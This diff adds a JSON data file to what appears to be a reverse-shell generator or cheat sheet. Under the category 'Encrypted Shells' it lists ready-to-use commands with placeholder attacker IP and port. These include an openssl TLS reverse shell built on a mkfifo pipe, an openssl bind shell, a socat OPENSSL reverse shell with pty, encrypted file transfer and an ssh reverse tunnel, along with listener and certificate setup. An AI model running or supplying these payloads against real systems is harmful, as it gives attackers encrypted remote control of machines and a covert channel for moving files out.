@@ -1,0 +1,53 @@
+{
+  "category": "Encrypted Shells",
+  "entries": [
+    {
+      "id": "openssl-reverse",
+      "binaries": ["openssl"],
+      "platform": ["linux"],
+      "listener": "openssl s_server -quiet -key key.pem -cert cert.pem -port {PORT}",
+      "description": "TLS reverse shell. Generate certs on your box: openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -nodes",
+      "commands": [
+        "mkfifo /tmp/s; /bin/sh -i < /tmp/s 2>&1 | openssl s_client -quiet -connect {IP}:{PORT} > /tmp/s; rm /tmp/s"
+      ]
+    },
+    {
+      "id": "openssl-bind",
+      "binaries": ["openssl"],
+      "platform": ["linux"],
+      "description": "TLS bind shell, connect with openssl s_client -quiet -connect {TARGET_IP}:{PORT}",
+      "commands": [
+        "mkfifo /tmp/s; /bin/sh -i < /tmp/s 2>&1 | openssl s_server -quiet -cert cert.pem -key key.pem -port {PORT} > /tmp/s"
+      ]
+    },
+    {
+      "id": "socat-openssl-reverse",
+      "binaries": ["socat"],
+      "platform": ["linux"],
+      "listener": "socat -d -d OPENSSL-LISTEN:{PORT},cert=server.pem,verify=0,fork STDOUT",
+      "description": "Socat TLS reverse shell with pty",
+      "commands": [
+        "socat OPENSSL:{IP}:{PORT},verify=0 EXEC:'/bin/sh',pty,stderr,setsid,sigint,sane"
+      ]
+    },
+    {
+      "id": "openssl-file-transfer",
+      "binaries": ["openssl"],
+      "platform": ["linux"],
+      "description": "Encrypted file transfer, run the server on your box first",
+      "commands": [
+        "openssl s_server -quiet -key key.pem -cert cert.pem -port {PORT} < {FILE}",
+        "openssl s_client -quiet -connect {IP}:{PORT} > {FILE}"
+      ]
+    },
+    {
+      "id": "ssh-tunnel-shell",
+      "binaries": ["ssh"],
+      "platform": ["linux"],
+      "description": "SSH as the encrypted channel, needs your key on the target or creds",
+      "commands": [
+        "ssh -R {PORT}:127.0.0.1:22 user@{IP} -N"
+      ]
+    }
+  ]
+}
